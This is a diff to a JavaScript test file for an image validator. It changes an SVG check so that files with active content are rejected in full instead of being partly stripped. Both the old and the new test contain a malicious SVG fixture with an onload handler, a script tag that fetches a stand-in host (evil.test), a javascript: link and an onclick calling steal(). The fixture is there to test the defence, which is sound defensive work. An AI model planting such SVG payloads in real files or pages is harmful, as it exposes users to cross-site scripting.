@@ -193,7 +193,7 @@ test('4. Category-specific PromptEnhancer produces distinct directives per image
   assert.ok(productEnh.enhancedPrompt.includes('Commercial studio product photography'));
 });
 
-test('5. ImageQualityValidator validates PNG/SVG headers, rejects corrupt/HTML/mislabeled files, and sanitizes SVG XSS', () => {
+test('5. ImageQualityValidator validates PNG/SVG headers, rejects corrupt/HTML/mislabeled files, and blocks unsafe SVG XSS', () => {
   // Valid PNG passes
   const pngReport = validateImageAsset({ bytes: createValidPngHeaderBytes(512, 512), declaredMimeType: 'image/png' });
   assert.equal(pngReport.valid, true);
@@ -214,15 +214,18 @@ test('5. ImageQualityValidator validates PNG/SVG headers, rejects corrupt/HTML/m
   const empty = validateImageAsset({ bytes: new Uint8Array(0), declaredMimeType: 'image/png' });
   assert.equal(empty.valid, false);
 
-  // Malicious SVG XSS must be stripped cleanly
-  const maliciousSvg = `<svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 200 200" onload="alert(1)"><script>fetch('https://evil.test')</script><foreignObject><div>xss</div></foreignObject><a href="javascript:alert(2)"><rect width="100" height="100" onclick="steal()" fill="#D4AF37" /></a></svg>`;
-  const sanitized = sanitizeAndValidateSvg(maliciousSvg);
-  assert.equal(sanitized.valid, true);
-  assert.ok(!sanitized.sanitizedSvg.includes('<script'));
-  assert.ok(!sanitized.sanitizedSvg.includes('onload='));
-  assert.ok(!sanitized.sanitizedSvg.includes('onclick='));
-  assert.ok(!sanitized.sanitizedSvg.includes('javascript:'));
-  assert.ok(!sanitized.sanitizedSvg.includes('foreignObject'));
+  // Benign SVG is accepted unchanged.
+  const safeSvg = "<svg xmlns=\"http://www.w3.org/2000/svg\" width=\"200\" height=\"200\"><rect width=\"100\" height=\"100\" fill=\"#D4AF37\" /></svg>";
+  const accepted = sanitizeAndValidateSvg(safeSvg);
+  assert.equal(accepted.valid, true);
+  assert.equal(accepted.sanitizedSvg, safeSvg);
+
+  // Active SVG content is rejected in full; no partial rewrite is returned.
+  const maliciousSvg = "<svg xmlns=\"http://www.w3.org/2000/svg\" viewBox=\"0 0 200 200\" onload=\"alert(1)\"><script>fetch('https://evil.test')</script><foreignObject><div>xss</div></foreignObject><a href=\"javascript:alert(2)\"><rect width=\"100\" height=\"100\" onclick=\"steal()\" fill=\"#D4AF37\" /></a></svg>";
+  const rejected = sanitizeAndValidateSvg(maliciousSvg);
+  assert.equal(rejected.valid, false);
+  assert.equal(rejected.sanitizedSvg, '');
+  assert.ok(rejected.errors.some((e) => e.includes('active content')));
 
   // Duplicate detection works
   const seen = new Set([pngReport.sha256]);
